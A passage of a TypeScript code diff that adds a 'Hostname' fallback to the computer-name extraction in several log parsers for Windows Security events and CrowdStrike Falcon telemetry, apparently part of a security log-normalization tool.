   if (!OBJ_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const objectName = line.match(/\b(?:ObjectName|ShareName|ObjectPath)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const objectType = line.match(/\bObjectType[=:\s]+([^\s,;<>]+)/i)?.[1];
   const subjectUser = line.match(/\b(?:SubjectUserName|AccountName)[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3374,7 +3646,8 @@ export function parseWinPolicyChange(line: string): NormalizedLog | null {
     4944,4945,4946,4947,4948,4949,4950,4951,4952,4954,4956,4957,4958,
     5447,6144,6145]);
   if (!POL_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const subjectUser = line.match(/\b(?:SubjectUserName|AccountName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const ruleName = line.match(/\b(?:RuleName|TaskName|PolicyName|ObjectName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const time = line.match(/\bTimeCreated[=:\s]+(\S+)/i)?.[1];
@@ -3400,7 +3673,8 @@ export function parseWinPrivilegeUse(line: string): NormalizedLog | null {
   if (!eidStr) return null;
   const eid = Number(eidStr);
   if (![4672, 4673, 4674].includes(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const subjectUser = line.match(/\b(?:SubjectUserName|AccountName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const privileges = line.match(/\bPrivilegeList[=:\s]+([^\r\n;]+)/i)?.[1]?.trim();
   const serviceName = line.match(/\bObjectName[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3429,7 +3703,8 @@ export function parseWinFirewallAudit(line: string): NormalizedLog | null {
   const FW_EIDS = new Set([4944,4945,4946,4947,4948,4949,4950,4951,4952,4954,4956,4957,4958,
     5024,5025,5027,5028,5029,5030,5032,5033,5034,5035,5037,5146,5147,5148,5149,5447]);
   if (!FW_EIDS.has(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const ruleName = line.match(/\b(?:RuleName|RuleId|FilterName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const profile = line.match(/\b(?:ProfileChanged|ActiveProfile|Profile)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const srcIp = line.match(/\b(?:SourceAddress|SrcAddress|IpAddress)[=:\s]+([\d.a-fA-F:]+)/i)?.[1];
@@ -3456,7 +3731,8 @@ export function parseWinProcessEvent(line: string): NormalizedLog | null {
   if (!eidStr) return null;
   const eid = Number(eidStr);
   if (![4688, 4689, 4696].includes(eid)) return null;
-  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1];
+  const computer = line.match(/\bComputer(?:Name)?[=:\s]+([^\s,;<>]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;<>]+)/i)?.[1];
   const newProcess = line.match(/\b(?:NewProcessName|ProcessName)[=:\s]+([^\s,;<>]+)/i)?.[1];
   const cmdLine = line.match(/\bCommandLine[=:\s]+(.+?)(?:\s+SubjectUserName=|$)/i)?.[1]?.trim();
   const subjectUser = line.match(/\b(?:SubjectUserName|CreatorUserName)[=:\s]+([^\s,;<>]+)/i)?.[1];
@@ -3488,7 +3764,8 @@ export function parseCrowdStrikeFalcon(line: string): NormalizedLog | null {
   if (!/crowdstrike|CrowdStrike|falcon.*sensor|event_simpleName=|CustomerIdHash=/i.test(line)) return null;
   if (!/event_simpleName=|ComputerName=|aid=|cid=/i.test(line)) return null;
   const eventName = line.match(/\bevent_simpleName[=:\s]+([^\s,;]+)/i)?.[1];
-  const computer = line.match(/\bComputerName[=:\s]+([^\s,;]+)/i)?.[1];
+  const computer = line.match(/\bComputerName[=:\s]+([^\s,;]+)/i)?.[1]
+    ?? line.match(/\bHostname[=:\s]+([^\s,;]+)/i)?.[1];
   const user = line.match(/\bUserName[=:\s]+([^\s,;]+)/i)?.[1];
   const fileName = line.match(/\bFileName[=:\s]+([^\s,;]+)/i)?.[1];
   const cmdLine = line.match(/\bCommandLine[=:\s]+"?([^",;]{0,200})"?/i)?.[1];
